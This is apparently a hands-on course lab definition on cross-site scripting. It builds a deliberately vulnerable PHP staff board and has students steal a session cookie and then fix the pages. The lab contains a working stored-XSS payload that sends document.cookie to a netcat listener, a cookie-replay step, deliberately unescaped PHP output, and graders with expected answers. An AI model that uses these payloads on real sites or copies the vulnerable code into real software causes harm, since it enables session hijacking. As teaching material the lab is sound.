@@ -1,0 +1,375 @@
+title: "Cross-site scripting: when a page runs the attacker's script"
+course: Security
+level: Intermediate
+minutes: 45
+summary: Plant a script in a guestbook, steal a signed-in user's session cookie with it, then fix the page so it can never happen again.
+vars:
+  port: { min: 8000, max: 8899 }
+  lport: { min: 9000, max: 9899 }
+  sid: { token: 12 }
+  pw: { token: 8 }
+  secret: { token: 8 }
+  who: { pick: [Maria, Tomas, Aisha, Kenji] }
+browser: true
+machines:
+  attacker: { ip: 10.0.0.20/24 }
+  victim:
+    ip: 10.0.0.30/24
+    setup: |
+      # The victim is a staff member who is already signed in on this machine: its browser
+      # already holds the site's session cookie, the way a real staff member's browser would
+      # after signing in once.
+      mkdir -p /tmp/.browser
+      printf '10.0.0.10\tFALSE\t/\tFALSE\t0\tsid\t{{sid}}\n' > /tmp/.browser/cookies
+      chown -R student /tmp/.browser
+  web:
+    ip: 10.0.0.10/24
+    setup: |
+      mkdir -p /srv/app
+      sqlite3 /srv/app/app.db "create table msgs(id integer primary key, author text, body text); insert into msgs(author,body) values('Sam','Welcome to the staff board!'),('Lee','Lunch is at noon.');"
+      chmod 777 /srv/app; chmod 666 /srv/app/app.db
+      cat > /srv/app/index.php <<'EOT'
+      <?php
+      // The staff board: shows every message and lets anyone add one.
+      $db = new PDO('sqlite:/srv/app/app.db');
+      if ($_SERVER['REQUEST_METHOD'] === 'POST') {
+          // The message text itself is sent safely with a prepared statement.
+          $st = $db->prepare("insert into msgs(author, body) values(?, ?)");
+          $st->execute([$_POST['author'] ?? 'anon', $_POST['body'] ?? '']);
+      }
+      ?>
+      <html><body>
+      <h1>Staff board</h1>
+      <p><a href="search.php">Search the board</a> | <a href="login.php">Staff sign in</a></p>
+      <?php
+      foreach ($db->query("select author, body from msgs order by id") as $m) {
+          echo "<p><b>" . $m['author'] . ":</b> " . $m['body'] . "</p>\n";
+      }
+      ?>
+      <form method="post" action="index.php">
+      <p>Name: <input name="author"></p>
+      <p>Message: <input name="body" size="50"></p>
+      <p><input type="submit" value="Post"></p>
+      </form>
+      </body></html>
+      EOT
+      cat > /srv/app/search.php <<'EOT'
+      <?php
+      // Searches the messages for a word and says what was searched for.
+      $db = new PDO('sqlite:/srv/app/app.db');
+      $q = $_GET['q'] ?? '';
+      ?>
+      <html><body>
+      <h1>Search the board</h1>
+      <form method="get" action="search.php">
+      <input name="q"> <input type="submit" value="Search">
+      </form>
+      <?php
+      if ($q !== '') {
+          echo "<p>You searched for: " . $q . "</p>\n";
+          $st = $db->prepare("select author, body from msgs where body like ?");
+          $st->execute(['%' . $q . '%']);
+          foreach ($st as $m) { echo "<p>" . htmlspecialchars($m['author']) . " wrote: " . htmlspecialchars($m['body']) . "</p>\n"; }
+      }
+      ?>
+      <p><a href="index.php">Back to the board</a></p>
+      </body></html>
+      EOT
+      cat > /srv/app/login.php <<'EOT'
+      <?php
+      // Signs a staff member in and hands out the session cookie "sid".
+      if (($_POST['user'] ?? '') === '{{who}}' && ($_POST['pw'] ?? '') === '{{pw}}') {
+          setcookie('sid', '{{sid}}', 0, '/');
+          echo "<html><body><p>Signed in.</p><a href=\"staff.php\">Staff area</a></body></html>";
+      } else {
+          echo "<html><body><p>Wrong name or password.</p></body></html>";
+      }
+      EOT
+      cat > /srv/app/staff.php <<'EOT'
+      <?php
+      // A page for signed-in staff only. The session cookie is the only proof of who you are.
+      if (($_COOKIE['sid'] ?? '') !== '{{sid}}') {
+          http_response_code(403);
+          echo "<html><body><p>Please sign in first. This page is for staff only.</p></body></html>";
+          exit;
+      }
+      echo "<html><body><h1>Staff area</h1><p>Welcome back, {{who}}.</p><p>Today's door code: {{secret}}</p><p><a href=\"index.php\">Board</a></p></body></html>";
+      EOT
+      setsid php84 -S 0.0.0.0:{{port}} -t /srv/app >/var/log/php.log 2>&1 </dev/null &
+      for i in $(seq 30); do ss -tln | grep -q ":{{port}} " && break; sleep 1; done
+intro: |
+  **web** runs a small staff board written in **PHP** with a **SQLite** database, on port
+  `{{port}}`. Anyone can read and post messages at `/index.php`. There is also a search box at
+  `/search.php`, and a staff sign-in at `/login.php` that leads to a private page, `/staff.php`.
+
+  **victim** belongs to a staff member, **{{who}}**, who is already signed in there: the browser
+  on **victim** already holds the site's **session cookie**, a small piece of text the site gives
+  out after sign-in so it can recognize that visitor again without asking for the password every
+  time. Whoever can show that cookie to the site is treated as **{{who}}**.
+
+  A web page that prints a visitor's own text back into the page, without changing it first, lets
+  that visitor's text be read as **HTML** and even as a **script** by any browser that loads the
+  page. The browser has no way to tell "the site's own code" from "text a visitor typed that ended
+  up on the page" — it just runs whatever script tags are there. This is called **cross-site
+  scripting**, or **XSS**. There are two common kinds:
+
+  - **Reflected XSS**: the malicious text comes from the address (a link or a search box) and is
+    printed straight back in the answer. It only runs for whoever opens that one link.
+  - **Stored XSS**: the malicious text is saved on the server (here, in the messages table) and
+    printed every time *anyone* opens the page that shows it — including a staff member.
+
+  A script that runs inside the victim's browser can read `document.cookie` (the site's own
+  cookies for that page, as text) and send it to any address, including one you control. Whoever
+  receives it can then use that cookie to act as the victim, without ever knowing their password.
+
+  The fix is to **escape** the visitor's text before printing it: turn `<`, `>`, `&` and quotes into
+  harmless text such as `&lt;` so the browser shows them instead of obeying them. PHP's
+  `htmlspecialchars($text)` does this. A second layer of defence is to mark the session cookie
+  **HttpOnly**, which tells the browser to keep that cookie away from scripts entirely, even if
+  one does run.
+
+  **Warning:** Only attack systems you own or have written permission to test, exactly as you do
+  here. Trying this on a real site is illegal.
+
+  **Before you start:**
+
+  - You are signed in as `student` on every machine and can use `sudo` without a password.
+  - Each machine has a tab and two terminals, **Terminal 1** and **Terminal 2**.
+  - To save text to a file, use `echo TEXT > FILE`, or the **File editor** button. On **web** the
+    site is in `/srv/app`; turn on "Use sudo" in the File editor to change it, since it belongs to root.
+  - A word in CAPITALS in an example is a placeholder: replace it with your own value.
+  - The **Web browser** button opens a small browser for the machine whose tab is currently
+    selected. Pick a machine's tab, click **Web browser**, type an address such as
+    `http://10.0.0.10:{{port}}/index.php`, and press Enter. Scripts on the page really run. A page
+    loaded on **victim**'s browser runs with **victim**'s cookies, exactly like {{who}} browsing
+    the site on their own computer.
+  - `curl -s ADDRESS` fetches an address from the command line and prints the answer. Every task
+    below can also be checked and solved with `curl`, so the grader does not need the browser —
+    but looking in the browser is the easiest way to see what is really happening.
+tasks:
+  - title: Use the board normally
+    text: |
+      Look at the staff board the way a normal visitor would, either by opening
+      `http://10.0.0.10:{{port}}/index.php` in the **Web browser** on **attacker**, or with:
+
+      ```
+      curl -s 'http://10.0.0.10:{{port}}/index.php'
+      ```
+
+      Find the very first message on the board, posted when the site was set up, and read who
+      posted it.
+
+      **Save your answer:** that author's name in the file `~/welcome-author.txt` on **attacker**.
+    hint: "The first message says \"Welcome to the staff board!\". Who is `<b>...</b>` before it?"
+    check:
+      on: attacker
+      run: |
+        f=/home/student/welcome-author.txt
+        [ -s "$f" ] || { echo "welcome-author.txt is missing or empty in the home folder on attacker."; exit 1; }
+        [ "$(tr -d ' \t\r\n' < "$f")" = "Sam" ] || { echo "That is not the author of the welcome message."; exit 1; }
+
+  - title: Reflected XSS on the search page
+    text: |
+      `/search.php?q=TEXT` prints "You searched for: TEXT" above the results. Try it:
+
+      ```
+      curl -s 'http://10.0.0.10:{{port}}/search.php?q=cat'
+      ```
+
+      The page glues your text straight into that line without changing it. If your text is a
+      `<script>` tag, the page prints it unchanged, and a browser that loads the page runs it as
+      a real script instead of showing it as text. This is **reflected** XSS: the attack is in the
+      address itself, not saved anywhere.
+
+      Build an address whose answer contains a **working, complete `<script>...</script>` tag**,
+      for example one that does nothing more than call `alert(1)`:
+
+      ```
+      curl -s -G 'http://10.0.0.10:{{port}}/search.php' --data-urlencode 'q=<script>alert(1)</script>'
+      ```
+
+      - `-G` puts the data in the address's query string instead of the request body.
+      - `--data-urlencode` encodes spaces and special characters for you, so you can type the
+        script text as plain text.
+
+      Check the answer: the line `You searched for: <script>alert(1)</script>` must appear with
+      the tag **exactly as written**, not as `&lt;script&gt;`. If it is escaped, it will not run in
+      a real browser.
+
+      **Save your answer:** that whole line from the answer (starting with `You searched for:`)
+      in the file `~/reflected-line.txt` on **attacker**. You will fix this page later in the lab,
+      so save the line now, while the tag is still unescaped.
+    hint: "curl the address you built and copy the line that starts with \"You searched for:\" into the file, exactly as it was printed."
+    points: 2
+    check:
+      on: attacker
+      run: |
+        f=/home/student/reflected-line.txt
+        [ -s "$f" ] || { echo "reflected-line.txt is missing or empty in the home folder on attacker."; exit 1; }
+        out=$(cat "$f")
+        grep -qi 'You searched for:' <<<"$out" || { echo "That does not look like the line from search.php."; exit 1; }
+        grep -qi '<script[^>]*>alert(1)' <<<"$out" || { echo "The saved line does not contain a working <script>alert(1)</script> tag; it may be escaped."; exit 1; }
+
+  - title: Stored XSS steals a cookie
+    text: |
+      This time, make your script **stay on the server**. First, open a listener on **attacker**
+      that saves whatever it receives:
+
+      ```
+      nc -lk -p {{lport}} >> ~/capture.log &
+      ```
+
+      - `nc -l` listens for connections instead of making one. `-p {{lport}}` sets the port.
+      - `-k` keeps listening after each visitor, instead of quitting after the first one.
+      - `>> ~/capture.log` appends everything it receives to a file. The trailing `&` runs it in
+        the background so your terminal is free again.
+
+      Now post a message on the board (`/index.php`) whose text is a script that sends
+      `document.cookie` (the page's own cookies, as text) to your listener:
+
+      ```
+      curl -s --data-urlencode 'author=you' --data-urlencode "body=<script>new Image().src='http://10.0.0.20:{{lport}}/steal?c='+document.cookie</script>" 'http://10.0.0.10:{{port}}/index.php'
+      ```
+
+      - `new Image().src = ADDRESS` makes the browser fetch an image address as a side effect —
+        a common way a script quietly sends data out. The message board saves this text exactly
+        as you typed it and prints it back, unescaped, to every visitor.
+
+      The message is now stored. Whenever anyone opens `/index.php`, their browser will try to
+      "load an image" from your listener's address, cookies and all.
+
+      Now be the **victim**: on **victim**'s tab, open the **Web browser** and load
+      `http://10.0.0.10:{{port}}/index.php`. {{who}}'s browser runs the stored script using
+      {{who}}'s own cookies, and your listener on **attacker** receives a request that ends with
+      `/steal?c=sid=THEVALUE`.
+
+      Look at `~/capture.log` on **attacker** and find that line.
+
+      **Save your answer:** just `THEVALUE` (the text after `sid=`, with nothing else) in the file
+      `~/stolen-cookie.txt` on **attacker**.
+    hint: |
+      `grep 'GET /steal' ~/capture.log` shows the request line. The value is between `sid=` and
+      the following space. `sed 's#.*sid=##; s# .*##'` on that line gets just the value.
+    points: 2
+    check:
+      - on: web
+        run: |
+          sqlite3 /srv/app/app.db "select body from msgs" | grep -qi '<script' || { echo "No stored message on the board contains a script tag yet."; exit 1; }
+      - on: attacker
+        run: |
+          f=/home/student/stolen-cookie.txt
+          [ -s "$f" ] || { echo "stolen-cookie.txt is missing or empty in the home folder on attacker."; exit 1; }
+          [ "$(tr -d ' \t\r\n' < "$f")" = "{{sid}}" ] || { echo "That is not the cookie value that was captured."; exit 1; }
+
+  - title: Act as the victim with the stolen cookie
+    text: |
+      A session cookie is the *only* thing `/staff.php` checks. Anyone who sends it is treated as
+      {{who}}, no password needed. Use the cookie you captured to read the staff-only page from
+      **attacker**, with the `-b` option, which sends a cookie you give it on the command line:
+
+      ```
+      curl -s -b "sid=VALUE" 'http://10.0.0.10:{{port}}/staff.php'
+      ```
+
+      Replace `VALUE` with the cookie you saved in the last task.
+
+      **Save your answer:** today's door code shown on that page, in the file `~/door-code.txt`
+      on **attacker**.
+    hint: "cat ~/stolen-cookie.txt to see the value, then put it after sid= in the -b option."
+    points: 2
+    check:
+      on: attacker
+      run: |
+        f=/home/student/door-code.txt
+        [ -s "$f" ] || { echo "door-code.txt is missing or empty in the home folder on attacker."; exit 1; }
+        [ "$(tr -d ' \t\r\n' < "$f")" = "{{secret}}" ] || { echo "That is not today's door code."; exit 1; }
+
+  - title: Fix both pages
+    text: |
+      Now be the developer. Edit `/srv/app/search.php` and `/srv/app/index.php` on **web** so that
+      visitor text is never run as HTML or script, only shown as plain text.
+
+      Wrap every piece of visitor text you print with `htmlspecialchars()`:
+
+      ```php
+      echo htmlspecialchars($text);
+      ```
+
+      `htmlspecialchars` turns `<`, `>`, `&` and quotes into safe text such as `&lt;`, so the
+      browser displays them as characters instead of obeying them.
+
+      - In `search.php`, apply it to `$q` on the "You searched for:" line.
+      - In `index.php`, apply it to `$m['author']` and `$m['body']` in the loop that prints the
+        messages.
+
+      Both pages must still work normally afterwards: a plain search such as `?q=cat` must still
+      show "You searched for: cat", and a plain message must still show on the board.
+    hint: "Change `echo \"...\" . $q;` to use `htmlspecialchars($q)` in its place, and likewise for `$m['author']` and `$m['body']`."
+    points: 2
+    check:
+      on: web
+      run: |
+        get() { curl -s -m 10 -G "http://127.0.0.1:{{port}}/search.php" --data-urlencode "$1"; }
+        out=$(get "q=cat") || { echo "search.php does not answer."; exit 1; }
+        grep -q "You searched for: cat" <<<"$out" || { echo "A normal search no longer shows what was searched for."; exit 1; }
+        out=$(get "q=<script>alert(2)</script>")
+        grep -qi '<script[^>]*>alert(2)' <<<"$out" && { echo "search.php still prints a working <script> tag."; exit 1; }
+        out=$(curl -s -m 10 "http://127.0.0.1:{{port}}/index.php") || { echo "index.php does not answer."; exit 1; }
+        grep -q "Welcome to the staff board!" <<<"$out" || { echo "A normal message no longer shows on the board."; exit 1; }
+        grep -qi '<script[^>]*>' <<<"$out" && { echo "index.php still prints a working <script> tag from a stored message."; exit 1; }
+        exit 0
+
+  - title: Mark the session cookie HttpOnly
+    text: |
+      Even with both pages fixed, a future mistake elsewhere on the site could print visitor text
+      again. A second layer of defence is to keep scripts away from the cookie entirely.
+
+      Edit `/srv/app/login.php` on **web**. It currently sets the cookie like this:
+
+      ```php
+      setcookie('sid', '{{sid}}', 0, '/');
+      ```
+
+      PHP's `setcookie` also takes an **options array** where you can add `'httponly' => true`.
+      With that flag, the cookie is still sent to the server on every request, but
+      `document.cookie` in a script can no longer read it:
+
+      ```php
+      setcookie('sid', $value, ['path' => '/', 'httponly' => true]);
+      ```
+
+      Make that change, then sign in and look at the response headers with `curl -i` (`-i` shows
+      the headers above the page):
+
+      ```
+      curl -s -i -d 'user={{who}}' -d 'pw={{pw}}' 'http://10.0.0.10:{{port}}/login.php'
+      ```
+
+      The `Set-Cookie:` header in the answer must now contain the word `HttpOnly`.
+    hint: "Replace the whole setcookie(...) line with the version above that uses an options array."
+    check:
+      on: web
+      run: |
+        out=$(curl -s -i -m 10 -d 'user={{who}}' -d 'pw={{pw}}' "http://127.0.0.1:{{port}}/login.php") || { echo "login.php does not answer."; exit 1; }
+        grep -qi "^Set-Cookie:.*sid=.*HttpOnly" <<<"$out" || { echo "The Set-Cookie header does not mark sid as HttpOnly yet."; exit 1; }
+        grep -qi "Signed in" <<<"$out" || { echo "Signing in with the right name and password no longer works."; exit 1; }
+
+  - title: Why the fixes work
+    text: |
+      Answer these questions about the attack and the fixes, in your own words.
+    questions:
+      - ask: |
+          A script run by a stored XSS attack sent "{{who}}'s" own cookie to the attacker. Whose
+          browser actually ran that script: the attacker's, or the victim's?
+        choices: [The attacker's browser, The victim's browser]
+        answer: The victim's browser
+      - ask: |
+          `htmlspecialchars()` stops the browser from running a visitor's `<script>` tag as code.
+          What does it do to the text instead, and why does that keep a normal message (with no
+          `<` or `>` in it) looking exactly the same?
+        lines: 4
+      - ask: |
+          HttpOnly stops a script from reading the cookie with `document.cookie`. Name one thing
+          HttpOnly does **not** protect against, so escaping output (the fix in the last task) is
+          still necessary even with HttpOnly turned on.
+        lines: 4
